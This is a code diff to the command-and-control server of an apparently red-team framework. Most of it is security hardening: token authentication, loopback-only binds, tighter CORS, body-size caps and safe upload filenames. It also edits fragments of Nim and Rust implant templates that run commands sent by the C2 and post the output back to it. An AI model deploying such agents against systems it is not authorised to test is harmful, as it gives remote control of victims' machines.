@@ -20,9 +20,12 @@ import * as https from 'https';
 import * as fs from 'fs';
 import * as path from 'path';
 import * as url from 'url';
+import { app } from 'electron';
 import { EventEmitter } from 'events';
-import { CollabHub } from './collab-hub';
+import { createHash, timingSafeEqual } from 'crypto';
 import type { ProfileManager } from './profile-manager';
+
+const MAX_BODY_BYTES = 8 * 1024 * 1024;
 
 export interface C2Agent {
   id: string;
@@ -56,6 +59,8 @@ export interface C2Config {
   jitter: number;
   userAgent: string;
   profileName: string;
+  /** When set, every /c2 and /api route requires this value in X-RedHawk-Token. */
+  authToken?: string;
 }
 
 const DEFAULT_CONFIG: C2Config = {
@@ -66,7 +71,31 @@ const DEFAULT_CONFIG: C2Config = {
   jitter: 3,
   userAgent: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36',
   profileName: 'default',
+  authToken: '',
 };
+
+function isLoopback(host: string): boolean {
+  const h = host.trim().toLowerCase().replace(/^\[|\]$/g, '');
+  return h === '127.0.0.1' || h === 'localhost' || h === '::1';
+}
+
+/** Hash both sides so the comparison is constant-width and constant-time. */
+function tokenMatches(supplied: string, expected: string): boolean {
+  const a = createHash('sha256').update(supplied).digest();
+  const b = createHash('sha256').update(expected).digest();
+  return timingSafeEqual(a, b);
+}
+
+/** Same-millisecond uploads must not overwrite each other. */
+function uniqueUpload(dir: string, name: string): string {
+  let candidate = name;
+  let n = 1;
+  while (fs.existsSync(path.join(dir, candidate))) {
+    candidate = `${n}_${name}`;
+    n += 1;
+  }
+  return candidate;
+}
 
 export class C2Server extends EventEmitter {
   private config: C2Config;
@@ -75,7 +104,6 @@ export class C2Server extends EventEmitter {
   private tasks: Map<string, C2Task> = new Map();
   private running = false;
   private pollClients: Map<string, any[]> = new Map(); // agentId -> response queue
-  collabHub: CollabHub | null = null;
   private profileManager: ProfileManager | null = null;
   private resolvedProfile: any = null;
 
@@ -100,14 +128,18 @@ export class C2Server extends EventEmitter {
     });
   }
 
-  attachCollab(hub: CollabHub) {
-    this.collabHub = hub;
-  }
-
   start(): Promise<boolean> {
     return new Promise((resolve) => {
       if (this.running) {
         resolve(true);
+        return;
+      }
+
+      // Same rule as the Rust listener: a non-loopback bind without a token is
+      // an open C2 on the LAN. Refuse it rather than defaulting to open.
+      if (!this.config.authToken && !isLoopback(this.config.listenHost)) {
+        this.emit('error', 'refusing to bind a non-loopback address without an auth token');
+        resolve(false);
         return;
       }
 
@@ -164,7 +196,27 @@ export class C2Server extends EventEmitter {
     return { ...this.config };
   }
 
+  /** Config safe to return over HTTP or to the renderer: never the token. */
+  getPublicConfig(): Omit<C2Config, 'authToken'> & { authEnabled: boolean } {
+    const { authToken: _authToken, ...rest } = this.config;
+    return { ...rest, authEnabled: Boolean(_authToken) };
+  }
+
   updateConfig(updates: Partial<C2Config>): void {
+    // Listener identity and auth cannot be changed through the API while it is
+    // running, otherwise a caller could disable authentication on the live
+    // listener.
+    if (this.running) {
+      const locked: (keyof C2Config)[] = [
+        'authToken',
+        'listenHost',
+        'listenPort',
+        'useHttps',
+        'sslCert',
+        'sslKey',
+      ];
+      for (const key of locked) delete updates[key];
+    }
     this.config = { ...this.config, ...updates };
   }
 
@@ -525,7 +577,7 @@ while true:
   if resp.hasKey("task") and resp["task"].hasKey("command"):
     let cmd = resp["task"]["command"].getStr()
     let output = execProcess(cmd).strip()
-    sendResult("0", output)
+    sendResult(resp["task"]["id"].getStr(), output)
   sleep(5000)`.trim();
 
       // ── Rust (compiled) ──
@@ -561,7 +613,8 @@ fn main() {
                             Err(e) => format!("Error: {}", e),
                         };
                         
-                        let result = serde_json::json!({"taskId": "0", "agentId": agent_id, "output": result_text, "status": "completed"});
+                        let task_id = task.get("id").and_then(|v| v.as_str()).unwrap_or("0").to_string();
+                        let result = serde_json::json!({"taskId": task_id, "agentId": agent_id, "output": result_text, "status": "completed"});
                         let _ = client.post(format!("{}/c2/result", c2)).json(&result).send();
                     }
                 }
@@ -609,12 +662,17 @@ fn main() {
 
   private handleRequest(req: http.IncomingMessage, res: http.ServerResponse) {
     const parsed = url.parse(req.url || '', true);
-    const pathname = parsed.pathname;
+    const pathname = parsed.pathname || '';
+    const isApi = pathname.startsWith('/api/');
 
-    // CORS headers for Web UI
-    res.setHeader('Access-Control-Allow-Origin', '*');
-    res.setHeader('Access-Control-Allow-Methods', 'GET, POST, OPTIONS, PATCH, DELETE');
-    res.setHeader('Access-Control-Allow-Headers', 'Content-Type');
+    // C2 agent endpoints keep permissive CORS (agents call from anywhere).
+    // The management API does not: a wildcard there lets any page the operator
+    // visits drive the listener.
+    if (!isApi) {
+      res.setHeader('Access-Control-Allow-Origin', '*');
+      res.setHeader('Access-Control-Allow-Methods', 'GET, POST, OPTIONS, PATCH, DELETE');
+      res.setHeader('Access-Control-Allow-Headers', 'Content-Type, X-RedHawk-Token');
+    }
 
     if (req.method === 'OPTIONS') {
       res.writeHead(204);
@@ -622,13 +680,37 @@ fn main() {
       return;
     }
 
+    if (this.config.authToken) {
+      const supplied = req.headers['x-redhawk-token'];
+      if (!supplied || !tokenMatches(Array.isArray(supplied) ? supplied[0] : supplied, this.config.authToken)) {
+        res.writeHead(401, { 'Content-Type': 'application/json' });
+        res.end(JSON.stringify({ error: 'unauthorized' }));
+        return;
+      }
+    }
+
     // Resolve profile on every request (in case config changes)
     this.resolveProfile();
 
-    // Parse body
+    // Parse body, capped so one request cannot exhaust memory.
     let body = '';
-    req.on('data', (chunk) => { body += chunk; });
+    let bodyBytes = 0;
+    let tooLarge = false;
+    req.on('data', (chunk) => {
+      if (tooLarge) return;
+      bodyBytes += chunk.length;
+      if (bodyBytes > MAX_BODY_BYTES) {
+        tooLarge = true;
+        body = '';
+        res.writeHead(413, { 'Content-Type': 'application/json' });
+        res.end(JSON.stringify({ error: 'body too large' }));
+        req.destroy();
+        return;
+      }
+      body += chunk;
+    });
     req.on('end', () => {
+      if (tooLarge) return;
       try {
         const checkinUri = this.profileUri('get');
         const resultUri = this.profileUri('post');
@@ -698,7 +780,6 @@ fn main() {
 
     if (nextTask) {
       nextTask.status = 'sent';
-      nextTask.completedAt = new Date().toISOString();
       response.task = { id: nextTask.id, command: nextTask.command };
       this.emit('taskSent', nextTask);
     }
@@ -713,9 +794,16 @@ fn main() {
     const data = JSON.parse(body);
     const { taskId, agentId, output, status } = data;
 
-    const task = this.tasks.get(taskId);
-    if (task) {
-      task.status = status || 'completed';
+    // A result only lands on a task that belongs to the reporting agent and is
+    // still awaiting output. Without both checks any client can overwrite
+    // another agent's task by id. There is no taskId "0" fallback: both shipped
+    // agents send the real id, and the fallback let any client target a victim's
+    // newest sent task without knowing it.
+    let task = taskId ? this.tasks.get(String(taskId)) : undefined;
+    if (task && task.agentId !== agentId) task = undefined;
+
+    if (task && task.status === 'sent') {
+      task.status = status === 'failed' ? 'failed' : 'completed';
       task.result = output || '';
       task.completedAt = new Date().toISOString();
       this.emit('taskResult', task);
@@ -729,28 +817,42 @@ fn main() {
   }
 
   private handleUpload(req: http.IncomingMessage, body: string, res: http.ServerResponse) {
+    const uploadDir = path.join(app.getPath('userData'), 'c2_uploads');
     try {
       const boundary = req.headers['content-type']?.split('boundary=')[1];
       if (boundary) {
-        // Parse multipart — for simplicity, save raw
-        const uploadDir = path.join(process.cwd(), 'c2_uploads');
+        // Multipart bodies are stored verbatim, boundary and headers included;
+        // the .multipart extension makes that explicit instead of implying a
+        // clean extracted file.
         if (!fs.existsSync(uploadDir)) fs.mkdirSync(uploadDir, { recursive: true });
-        const filename = `upload_${Date.now()}.bin`;
+        const filename = uniqueUpload(uploadDir, `upload_${Date.now()}.multipart`);
         fs.writeFileSync(path.join(uploadDir, filename), body);
         this.emit('fileUploaded', { filename, size: body.length });
       } else {
         // JSON with base64
         const data = JSON.parse(body);
-        if (data.filename && data.content) {
-          const uploadDir = path.join(process.cwd(), 'c2_uploads');
-          if (!fs.existsSync(uploadDir)) fs.mkdirSync(uploadDir, { recursive: true });
-          const buffer = Buffer.from(data.content, 'base64');
-          fs.writeFileSync(path.join(uploadDir, data.filename), buffer);
-          this.emit('fileUploaded', { filename: data.filename, size: buffer.length });
+        if (!data.filename || !data.content) {
+          res.writeHead(400, { 'Content-Type': 'application/json' });
+          res.end(JSON.stringify({ error: 'filename and content required' }));
+          return;
         }
+        if (!fs.existsSync(uploadDir)) fs.mkdirSync(uploadDir, { recursive: true });
+        const safeName = path.basename(String(data.filename)).replace(/[:\\/\0]/g, '_');
+        if (!safeName || safeName === '.' || safeName === '..') {
+          res.writeHead(400, { 'Content-Type': 'application/json' });
+          res.end(JSON.stringify({ error: 'invalid filename' }));
+          return;
+        }
+        const buffer = Buffer.from(data.content, 'base64');
+        const savedName = uniqueUpload(uploadDir, `${Date.now()}_${safeName}`);
+        fs.writeFileSync(path.join(uploadDir, savedName), buffer);
+        this.emit('fileUploaded', { filename: savedName, size: buffer.length });
       }
     } catch (err: any) {
       this.emit('error', `Upload error: ${err.message}`);
+      res.writeHead(500, { 'Content-Type': 'application/json' });
+      res.end(JSON.stringify({ error: 'upload failed' }));
+      return;
     }
 
     this.applyProfileResponse('upload', res);
@@ -807,17 +909,14 @@ fn main() {
     };
 
     try {
-      // Route collab requests to the hub
-      if (pathname?.startsWith('/api/collab/') && this.collabHub) {
-        const parsedBody = body ? JSON.parse(body) : {};
-        const result = this.collabHub.handleApi(pathname, parsedBody, method);
-        respond(result.data, result.status);
-        return;
-      }
-
       switch (pathname) {
         case '/api/status':
-          respond({ running: this.running, agents: this.agents.size, tasks: this.tasks.size, config: this.config });
+          respond({
+            running: this.running,
+            agents: this.agents.size,
+            tasks: this.tasks.size,
+            config: this.getPublicConfig(),
+          });
           break;
 
         case '/api/agents':
@@ -828,9 +927,9 @@ fn main() {
           if (method === 'POST') {
             const updates = JSON.parse(body);
             this.updateConfig(updates);
-            respond({ status: 'ok', config: this.config });
+            respond({ status: 'ok', config: this.getPublicConfig() });
           } else {
-            respond(this.config);
+            respond(this.getPublicConfig());
           }
           break;
 
